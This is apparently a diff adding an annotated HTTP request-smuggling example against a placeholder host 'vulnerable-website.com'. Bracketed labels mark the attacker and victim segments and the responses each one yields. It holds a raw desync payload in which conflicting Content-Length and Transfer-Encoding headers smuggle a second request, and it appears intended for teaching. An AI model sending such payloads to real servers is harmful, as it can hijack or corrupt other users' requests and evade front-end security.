@@ -1,0 +1,17 @@
+{[!!!attacker!!!]POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 4[!!!visible - TE not supported!!!]
+Transfer-Encoding: chunked[!!!hidden - not supported!!!]
+
+25
+}[!!!response 1 here!!!]{[!!!attacker!!!]SMUGGLED / HTTP/1.1
+Host: blah
+Content-Length: 20
+
+x=
+0
+
+[!!!victim!!!]GET / HTTP/}[!!!response 2 here - 501 error!!!]{[!!!invalid request - discard!!!]1.1
+Host: blah
+
+}{
